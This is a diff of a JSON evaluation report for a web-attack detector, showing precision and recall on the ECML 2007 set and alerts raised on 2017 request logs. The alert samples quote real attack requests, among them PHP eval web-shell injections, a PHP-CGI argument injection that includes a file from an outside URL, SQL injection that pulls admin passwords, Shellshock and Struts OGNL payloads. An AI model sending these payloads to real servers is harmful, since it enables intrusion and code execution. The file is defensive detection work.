@@ -1,5 +1,5 @@
 {
-  "generated_at": "2026-12-20T06:49:22+00:00",
+  "generated_at": "2026-12-20T07:30:01+00:00",
   "ecml2007": {
     "train": {
       "Valid": 24504
@@ -19,46 +19,46 @@
       "paths": 24504,
       "parameters": 157466,
       "judged_parameters": 0,
-      "learned_at": "2026-12-20T06:49:48+00:00"
+      "learned_at": "2026-12-20T07:30:22+00:00"
     },
     "url_and_body": {
       "rules": {
-        "tp": 5460,
-        "fp": 15,
-        "tn": 10487,
-        "fn": 9650,
-        "precision": 0.9973,
+        "tp": 5461,
+        "fp": 16,
+        "tn": 10486,
+        "fn": 9649,
+        "precision": 0.9971,
         "recall": 0.3614,
         "f1": 0.5305,
         "accuracy": 0.6226,
-        "specificity": 0.9986,
+        "specificity": 0.9985,
         "recall_by_class": {
           "LdapInjection": 0.002,
           "OsCommanding": 0.523,
           "PathTransversal": 0.567,
           "SSI": 0.276,
           "SqlInjection": 0.387,
-          "XPathInjection": 0.146,
+          "XPathInjection": 0.147,
           "XSS": 0.671
         }
       },
       "rules_plus_baseline": {
-        "tp": 5460,
-        "fp": 15,
-        "tn": 10487,
-        "fn": 9650,
-        "precision": 0.9973,
+        "tp": 5461,
+        "fp": 16,
+        "tn": 10486,
+        "fn": 9649,
+        "precision": 0.9971,
         "recall": 0.3614,
         "f1": 0.5305,
         "accuracy": 0.6226,
-        "specificity": 0.9986,
+        "specificity": 0.9985,
         "recall_by_class": {
           "LdapInjection": 0.002,
           "OsCommanding": 0.523,
           "PathTransversal": 0.567,
           "SSI": 0.276,
           "SqlInjection": 0.387,
-          "XPathInjection": 0.146,
+          "XPathInjection": 0.147,
           "XSS": 0.671
         }
       },
@@ -67,21 +67,21 @@
         "/n0i7ZYqiu4Er_/pa_vf@ACrCv/etxheaogldeM/8T5tKYSoZOXTfJc/banaicit/tuezq4YfW/@httpsYg.tg/e5B/lyf57aiordun/bwpsGcQY.tiff?SEs7nrfpepnoemi=3204252&nnaSahq=4823524&vw",
         "/tXq9N9rF3t/npMIrTv../ni8hlge/nbccorwlol/8Csf/fnu2hbtotmoA/7d/ethn/ahlroae2nmti/3dpK/9r04cfg/nabaeEhwnar.bin?&fxAA9rHsu=;Tpsor$t&k5yRVsK37rXo=2epnodesaevaliEdr&",
         "/tjaeapbIus4ms/gwftcsdhhrpe/tqbPC2kC/ntPa/rtkenlegEa/8ikowP../zfPQf6qnG@zWmO5Xxl7/BukW6ynanchEree.shtml?",
+        "/3wbHDA/aUNxb7/tqBV/wDQWB/Igvmanvh/n5v6UxzKeYkh-TBBxTzt/teiooy6hdHmeiTg2GrlY/PbiframewKsmeta/nS528AhyT-0vva-iRX.gif?&h.flJs3=tB0OVsO&mnlt=1dascript~php-eysad&oa",
         "/IlniU4urdlina4zyvmZn/fh/iV/ivvpEJZChiGE3ea0eh7O/adntilimii/thGoCryvy0-oDDfvSN../eb9Hw9/dhofyR0/abetweenImuh-e9M/oseiuecostoteh/oX6lqspHDmT5mXJU.exe?&To359oxs4i",
         "/ZehnStt/Oax5roservicesf/EnWqnmdsTri4tdztatoi/dBXOKHSqRWSKAvI-H/h@QAlWza5F9Sqd3-A3/o3mDFglB1JU-Lw.png?MQlogp=%5D9%3DsOji6i7tetc+%3Fnt&7kgs=usol%3CLlttvm&c73sO=u",
-        "/tjp7mfhtmNlga93etsu/inaepae.php3?D.W1flv=iswuopoV&nsttsemwsSAaa=%5BleshahhciHdwf&r5=97075&HaV.WaaRzA=boot.ini&seEaduDdel9rk=s-h%29&sre3oreiZOfmrVt=eg35bglfy2if",
-        "/hsPjQ71B4lge7g/ei/eeocd7e/anHageeesl/-CSXjlZHM5i5Bwadmin/azwOgK-../rb.open5stbi4PH8acceptQ/iLIVfzNxyv_aWSldHNU.jpg?ctfisr4chgra=0141&si=96031175&a5ri=tnIFD%40&"
+        "/tjp7mfhtmNlga93etsu/inaepae.php3?D.W1flv=iswuopoV&nsttsemwsSAaa=%5BleshahhciHdwf&r5=97075&HaV.WaaRzA=boot.ini&seEaduDdel9rk=s-h%29&sre3oreiZOfmrVt=eg35bglfy2if"
       ]
     },
     "url_only": {
       "rules": {
-        "tp": 5307,
+        "tp": 5308,
         "fp": 14,
         "tn": 10488,
-        "fn": 9803,
+        "fn": 9802,
         "precision": 0.9974,
-        "recall": 0.3512,
-        "f1": 0.5195,
+        "recall": 0.3513,
+        "f1": 0.5196,
         "accuracy": 0.6167,
         "specificity": 0.9987,
         "recall_by_class": {
@@ -90,18 +90,18 @@
           "PathTransversal": 0.518,
           "SSI": 0.275,
           "SqlInjection": 0.384,
-          "XPathInjection": 0.146,
+          "XPathInjection": 0.147,
           "XSS": 0.657
         }
       },
       "rules_plus_baseline": {
-        "tp": 5307,
+        "tp": 5308,
         "fp": 14,
         "tn": 10488,
-        "fn": 9803,
+        "fn": 9802,
         "precision": 0.9974,
-        "recall": 0.3512,
-        "f1": 0.5195,
+        "recall": 0.3513,
+        "f1": 0.5196,
         "accuracy": 0.6167,
         "specificity": 0.9987,
         "recall_by_class": {
@@ -110,7 +110,7 @@
           "PathTransversal": 0.518,
           "SSI": 0.275,
           "SqlInjection": 0.384,
-          "XPathInjection": 0.146,
+          "XPathInjection": 0.147,
           "XSS": 0.657
         }
       },
@@ -131,14 +131,14 @@
     "benign_scored": 9652,
     "attacks": 11763,
     "rules": {
-      "tp": 7934,
+      "tp": 7936,
       "fp": 0,
       "tn": 9652,
-      "fn": 3829,
+      "fn": 3827,
       "precision": 1.0,
-      "recall": 0.6745,
-      "f1": 0.8056,
-      "accuracy": 0.8212,
+      "recall": 0.6747,
+      "f1": 0.8057,
+      "accuracy": 0.8213,
       "specificity": 1.0
     },
     "baseline": {
@@ -176,7 +176,7 @@
       },
       "cmdi": {
         "n": 89,
-        "rules": 0.663,
+        "rules": 0.685,
         "rules_plus_baseline": 0.888
       },
       "path-traversal": {
@@ -199,7 +199,7 @@
         "paths": 1578,
         "parameters": 15,
         "judged_parameters": 5,
-        "learned_at": "2026-12-20T06:54:32+00:00"
+        "learned_at": "2026-12-20T07:31:45+00:00"
       },
       "score": {
         "months": [
@@ -207,16 +207,57 @@
           "2017-03"
         ],
         "requests": 91838,
-        "alerts": 8,
-        "flagged_requests": 2081,
+        "alerts": 13,
+        "flagged_requests": 5127,
         "alerts_by_rule": {
+          "WEB-CODE-INJECTION": 5,
           "WEB-SQLI": 4,
           "ML-BASELINE": 2,
-          "WEB-ERROR-BURST": 1,
-          "WEB-XSS": 1
+          "WEB-XSS": 1,
+          "WEB-CMS-PROBE": 1
         }
       },
       "alerts": [
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "91.200.12.2",
+          "count": 3,
+          "details": [],
+          "sample": [
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1",
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1",
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "91.200.12.147",
+          "count": 1,
+          "details": [],
+          "sample": [
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "91.200.12.92",
+          "count": 2,
+          "details": [],
+          "sample": [
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1",
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "91.200.12.135",
+          "count": 2,
+          "details": [],
+          "sample": [
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1",
+            "POST /yp/product.php?pagesize=${${@eval%28$_POST[-62]%29}} HTTP/1.1"
+          ]
+        },
         {
           "rule": "WEB-SQLI",
           "ip": "27.206.71.52",
@@ -255,6 +296,17 @@
           ]
         },
         {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "182.201.217.120",
+          "count": 9,
+          "details": [],
+          "sample": [
+            "POST /product.php?pagesize=${@print(eval($_POST[c]))} HTTP/1.1",
+            "POST /product.php?pagesize=${@print(eval($_POST[c]))} HTTP/1.1",
+            "POST /product.php?pagesize=${@print(eval($_POST[c]))} HTTP/1.1"
+          ]
+        },
+        {
           "rule": "ML-BASELINE",
           "ip": "104.199.181.39",
           "count": 1,
@@ -263,17 +315,6 @@
           ],
           "sample": [
             "GET /?-d%20allow_url_include%3DOn+-d%20auto_prepend_file%3Dhttp://www.intecs.ru/sites/default/files/languages/30.txt HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "WEB-ERROR-BURST",
-          "ip": "188.227.174.94",
-          "count": 2073,
-          "details": [],
-          "sample": [
-            "GET /tg/c.zip HTTP/1.1",
-            "GET /tg/c.zip HTTP/1.1",
-            "GET /tg/c.zip HTTP/1.1"
           ]
         },
         {
@@ -295,6 +336,17 @@
           "sample": [
             "GET /(document.location.protocol HTTP/1.1"
           ]
+        },
+        {
+          "rule": "WEB-CMS-PROBE",
+          "ip": "1811 IPs",
+          "count": 5102,
+          "details": [],
+          "sample": [
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1"
+          ]
         }
       ]
     },
@@ -311,7 +363,7 @@
         "paths": 1801,
         "parameters": 23,
         "judged_parameters": 7,
-        "learned_at": "2026-12-20T06:57:23+00:00"
+        "learned_at": "2026-12-20T07:32:23+00:00"
       },
       "score": {
         "months": [
@@ -320,15 +372,16 @@
           "2017-06"
         ],
         "requests": 185007,
-        "alerts": 15,
-        "flagged_requests": 801,
+        "alerts": 16,
+        "flagged_requests": 8870,
         "alerts_by_rule": {
-          "WEB-ERROR-BURST": 4,
+          "WEB-CODE-INJECTION": 4,
           "WEB-SENSITIVE-FILE": 4,
           "ML-BASELINE": 3,
           "WEB-BACKUP-FILE": 2,
           "WEB-CMDI": 1,
-          "WEB-TRAVERSAL": 1
+          "WEB-TRAVERSAL": 1,
+          "WEB-CMS-PROBE": 1
         }
       },
       "alerts": [
@@ -339,6 +392,28 @@
           "details": [],
           "sample": [
             "GET /honeypot/u'GET%20/dana-na/auth/url_default/welcome.cgi%20HTTP/1.1/r/nAccept:%20*/*/r/nHost:%20www.www.www.www/r/nReferer:%20()%20%7B%20foo;%7D;echo;%20/usr"
+          ]
+        },
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "23.238.131.14",
+          "count": 15,
+          "details": [],
+          "sample": [
+            "POST //search.php?searchtype=5&tid=&area=@eval($_POST[c]) HTTP/1.1",
+            "POST //search.php?searchtype=5&tid=&area=@eval($_POST[c]) HTTP/1.1",
+            "POST //search.php?searchtype=5&tid=&area=@eval($_POST[c]) HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "204.13.67.139",
+          "count": 6,
+          "details": [],
+          "sample": [
+            "GET /index.php?s=my-show-id-1{~phpinfo()}.html HTTP/1.1",
+            "GET /index.php?s=my/show/id/%7B~phpinfo()%7D HTTP/1.1",
+            "GET /index.php?s=my-show-id-1{~phpinfo()}.html HTTP/1.1"
           ]
         },
         {
@@ -353,14 +428,24 @@
           ]
         },
         {
-          "rule": "WEB-ERROR-BURST",
-          "ip": "156.199.61.93",
-          "count": 57,
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "213.151.102.244",
+          "count": 2,
           "details": [],
           "sample": [
-            "GET /maccdc2012/http.log.gz HTTP/1.1",
-            "GET /maccdc2012/http.log.gz HTTP/1.1",
-            "GET /maccdc2012/http.log.gz HTTP/1.1"
+            "GET /index.php/Index/index/name/$%7B@phpinfo()%7D HTTP/1.1",
+            "GET /index.php/Index/index/name/$%7B@phpinfo%28%29%7D HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "172.247.157.20",
+          "count": 21,
+          "details": [],
+          "sample": [
+            "POST //search.php?searchtype=5&tid=&area=eval($_POST[c]) HTTP/1.1",
+            "POST //search.php?searchtype=5&tid=&area=eval($_POST[c]) HTTP/1.1",
+            "POST //search.php?searchtype=5&tid=&area=eval($_POST[c]) HTTP/1.1"
           ]
         },
         {
@@ -382,28 +467,6 @@
           "sample": [
             "GET /backup.sql.bz2 HTTP/1.1",
             "GET /backup.sql.bz2 HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "WEB-ERROR-BURST",
-          "ip": "211.174.125.235",
-          "count": 91,
-          "details": [],
-          "sample": [
-            "GET /maccdc2012/maccdc2012_full_alert.7z HTTP/1.1",
-            "GET /maccdc2012/http.log.gz HTTP/1.1",
-            "GET /maccdc2012/files.log.gz HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "WEB-ERROR-BURST",
-          "ip": "61.190.62.178",
-          "count": 189,
-          "details": [],
-          "sample": [
-            "GET /squid/access.log.gz HTTP/1.1",
-            "GET /squid/access.log.gz HTTP/1.1",
-            "GET /Security-Data-Analysis/Lab_1/conn.log.zip HTTP/1.1"
           ]
         },
         {
@@ -447,17 +510,6 @@
           ]
         },
         {
-          "rule": "WEB-ERROR-BURST",
-          "ip": "222.222.30.100",
-          "count": 434,
-          "details": [],
-          "sample": [
-            "GET /maccdc2012/conn.log.gz HTTP/1.1",
-            "GET /maccdc2012/weird.log.gz HTTP/1.1",
-            "GET /maccdc2012/conn.log.gz HTTP/1.1"
-          ]
-        },
-        {
           "rule": "ML-BASELINE",
           "ip": "119.28.21.54",
           "count": 1,
@@ -466,6 +518,17 @@
           ],
           "sample": [
             "GET /?redirect:$%7B%23matt%3d%20%23context.get('com.opensymphony.xwork2.dispatcher.HttpServletResponse'),%23matt.setContentType('text/plain'),%23matt.getWriter("
+          ]
+        },
+        {
+          "rule": "WEB-CMS-PROBE",
+          "ip": "2944 IPs",
+          "count": 8796,
+          "details": [],
+          "sample": [
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1"
           ]
         },
         {
@@ -492,7 +555,7 @@
         }
       ]
     },
-    "test_jul_sep": {
+    "test_jul_sep_after_fix": {
       "learn": {
         "months": [
           "2017-01",
@@ -508,7 +571,7 @@
         "paths": 2085,
         "parameters": 40,
         "judged_parameters": 8,
-        "learned_at": "2026-12-20T07:00:50+00:00"
+        "learned_at": "2026-12-20T07:33:44+00:00"
       },
       "score": {
         "months": [
@@ -517,17 +580,28 @@
           "2017-09"
         ],
         "requests": 173033,
-        "alerts": 14,
-        "flagged_requests": 125,
+        "alerts": 13,
+        "flagged_requests": 13189,
         "alerts_by_rule": {
-          "ML-BASELINE": 5,
+          "WEB-CODE-INJECTION": 4,
           "WEB-DESERIALIZATION": 4,
-          "WEB-ERROR-BURST": 2,
           "WEB-BACKUP-FILE": 2,
-          "WEB-TRAVERSAL": 1
+          "WEB-TRAVERSAL": 1,
+          "ML-BASELINE": 1,
+          "WEB-CMS-PROBE": 1
         }
       },
       "alerts": [
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "205.209.186.77",
+          "count": 2,
+          "details": [],
+          "sample": [
+            "GET /index.php?s=my-show-id-1{~phpinfo()}.html HTTP/1.1",
+            "GET /index.php?s=my/show/id/%7B~phpinfo()%7D HTTP/1.1"
+          ]
+        },
         {
           "rule": "WEB-TRAVERSAL",
           "ip": "205.209.186.77",
@@ -549,6 +623,17 @@
           ]
         },
         {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "119.28.61.153",
+          "count": 4,
+          "details": [],
+          "sample": [
+            "GET /.index.php?xo=echo(base64_decode('YWR6b250aWxvc2E=')); HTTP/1.1",
+            "GET /.index.php?xo=echo(base64_decode('YWR6b250aWxvc2E=')); HTTP/1.1",
+            "GET /.index.php?xo=echo(base64_decode('YWR6b250aWxvc2E=')); HTTP/1.1"
+          ]
+        },
+        {
           "rule": "WEB-DESERIALIZATION",
           "ip": "45.32.223.119",
           "count": 2,
@@ -559,6 +644,16 @@
           ]
         },
         {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "45.32.223.119",
+          "count": 2,
+          "details": [],
+          "sample": [
+            "GET /.index.php?xo=echo(base64_decode('YWR6b250aWxvc2E=')); HTTP/1.0",
+            "GET /.index.php?xo=echo(base64_decode('YWR6b250aWxvc2E=')); HTTP/1.0"
+          ]
+        },
+        {
           "rule": "WEB-DESERIALIZATION",
           "ip": "212.126.107.182",
           "count": 2,
@@ -566,6 +661,16 @@
           "sample": [
             "GET / HTTP/1.1",
             "GET / HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-CODE-INJECTION",
+          "ip": "212.126.107.182",
+          "count": 2,
+          "details": [],
+          "sample": [
+            "GET /.index.php?xo=echo(base64_decode('YWR6b250aWxvc2E=')); HTTP/1.1",
+            "GET /.index.php?xo=echo(base64_decode('YWR6b250aWxvc2E=')); HTTP/1.1"
           ]
         },
         {
@@ -589,79 +694,14 @@
           ]
         },
         {
-          "rule": "ML-BASELINE",
-          "ip": "37.17.172.122",
-          "count": 8,
-          "details": [
-            "parameter 'C': value outside its 8 known values"
-          ],
-          "sample": [
-            "GET /self.logs/?C=S&O=A HTTP/1.1",
-            "GET /self.logs/?C=M&O=A HTTP/1.1",
-            "GET /self.logs/?C=D&O=A HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "ML-BASELINE",
-          "ip": "54.193.106.52",
-          "count": 3,
-          "details": [
-            "parameter 'C': value outside its 8 known values"
-          ],
-          "sample": [
-            "HEAD /self.logs/?C=N&O=D HTTP/1.1",
-            "HEAD /self.logs/?C=M&O=A HTTP/1.1",
-            "HEAD /self.logs/?C=S&O=A HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "WEB-ERROR-BURST",
-          "ip": "173.208.169.26",
-          "count": 5,
+          "rule": "WEB-CMS-PROBE",
+          "ip": "4385 IPs",
+          "count": 13158,
           "details": [],
           "sample": [
-            "GET /blog/wp-admin/setup-config.php HTTP/1.1",
-            "GET /wp/wp-admin/setup-config.php HTTP/1.1",
-            "GET /old/wp-admin/setup-config.php HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "ML-BASELINE",
-          "ip": "34.230.86.195",
-          "count": 1,
-          "details": [
-            "parameter name 'amp;cn' is malformed (new parameter with unusual characters)",
-            "parameter name 'amp;refsrc' is malformed (new parameter with unusual characters)",
-            "parameter name 'amp;iid' is malformed (new parameter with unusual characters)",
-            "parameter name 'amp;uid' is malformed (new parameter with unusual characters)",
-            "parameter name 'amp;nid' is malformed (new parameter with unusual characters)"
-          ],
-          "sample": [
-            "GET /?t=1&amp;cn=ZmxleGlibGVfcmVjcw%3D%3D&amp;refsrc=email&amp;iid=4bfba245a5dc4303a449e7bc25896fc7&amp;uid=2883868559&amp;nid=244+276893704 HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "ML-BASELINE",
-          "ip": "13.56.163.235",
-          "count": 3,
-          "details": [
-            "parameter 'C': value outside its 8 known values"
-          ],
-          "sample": [
-            "HEAD /self.logs/?C=N&O=D HTTP/1.1",
-            "HEAD /self.logs/?C=M&O=A HTTP/1.1",
-            "HEAD /self.logs/?C=S&O=A HTTP/1.1"
-          ]
-        },
-        {
-          "rule": "WEB-ERROR-BURST",
-          "ip": "46.251.86.3",
-          "count": 84,
-          "details": [],
-          "sample": [
-            "GET /maccdc2012/http.log.gz HTTP/1.1",
-            "GET /maccdc2012/maccdc2012_full_alert.7z HTTP/1.1",
-            "GET /maccdc2012/maccdc2012_fast_alert.7z HTTP/1.1"
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1"
           ]
         },
         {
@@ -684,6 +724,132 @@
             "HEAD /wz.bak HTTP/1.1",
             "HEAD /wangzhan.bak HTTP/1.1",
             "HEAD /sql.bak HTTP/1.1"
+          ]
+        }
+      ]
+    },
+    "test_oct_dec": {
+      "learn": {
+        "months": [
+          "2017-01",
+          "2017-02",
+          "2017-03",
+          "2017-04",
+          "2017-05",
+          "2017-06",
+          "2017-07",
+          "2017-08",
+          "2017-09"
+        ],
+        "requests": 487664,
+        "used": 487664,
+        "skipped": 57909,
+        "paths": 3778,
+        "parameters": 67,
+        "judged_parameters": 16,
+        "learned_at": "2026-12-20T07:35:27+00:00"
+      },
+      "score": {
+        "months": [
+          "2017-10",
+          "2017-11",
+          "2017-12"
+        ],
+        "requests": 235884,
+        "alerts": 9,
+        "flagged_requests": 15549,
+        "alerts_by_rule": {
+          "WEB-SCANNER": 6,
+          "WEB-SQLI": 1,
+          "WEB-TRAVERSAL": 1,
+          "WEB-CMS-PROBE": 1
+        }
+      },
+      "alerts": [
+        {
+          "rule": "WEB-SQLI",
+          "ip": "58.218.200.115",
+          "count": 1,
+          "details": [],
+          "sample": [
+            "GET //NewsType.asp?SmallClass=%27%20union%20select%200,username%2BCHR(124)%2Bpassword,2,3,4,5,6,7,8,9%20from%20admin%20union%20select%20*%20from%20news%20where%"
+          ]
+        },
+        {
+          "rule": "WEB-TRAVERSAL",
+          "ip": "173.212.209.234",
+          "count": 5,
+          "details": [],
+          "sample": [
+            "POST /cgi-bin/php?%2D%64+%61%6C%6C%6F%77%5F%75%72%6C%5F%69%6E%63%6C%75%64%65%3D%6F%6E+%2D%64+%73%61%66%65%5F%6D%6F%64%65%3D%6F%66%66+%2D%64+%73%75%68%6F%73%69%6",
+            "POST /cgi-bin/php5?%2D%64+%61%6C%6C%6F%77%5F%75%72%6C%5F%69%6E%63%6C%75%64%65%3D%6F%6E+%2D%64+%73%61%66%65%5F%6D%6F%64%65%3D%6F%66%66+%2D%64+%73%75%68%6F%73%69%",
+            "POST /cgi-bin/php-cgi?%2D%64+%61%6C%6C%6F%77%5F%75%72%6C%5F%69%6E%63%6C%75%64%65%3D%6F%6E+%2D%64+%73%61%66%65%5F%6D%6F%64%65%3D%6F%66%66+%2D%64+%73%75%68%6F%73%"
+          ]
+        },
+        {
+          "rule": "WEB-CMS-PROBE",
+          "ip": "4987 IPs",
+          "count": 15536,
+          "details": [],
+          "sample": [
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1",
+            "GET /wp-login.php HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-SCANNER",
+          "ip": "13.57.10.111",
+          "count": 2,
+          "details": [],
+          "sample": [
+            "GET / HTTP/1.1",
+            "GET / HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-SCANNER",
+          "ip": "78.109.23.1",
+          "count": 1,
+          "details": [],
+          "sample": [
+            "GET / HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-SCANNER",
+          "ip": "176.36.117.185",
+          "count": 1,
+          "details": [],
+          "sample": [
+            "GET / HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-SCANNER",
+          "ip": "144.217.94.195",
+          "count": 1,
+          "details": [],
+          "sample": [
+            "GET / HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-SCANNER",
+          "ip": "144.217.94.96",
+          "count": 1,
+          "details": [],
+          "sample": [
+            "GET / HTTP/1.1"
+          ]
+        },
+        {
+          "rule": "WEB-SCANNER",
+          "ip": "185.170.42.18",
+          "count": 1,
+          "details": [],
+          "sample": [
+            "GET / HTTP/1.1"
           ]
         }
       ]
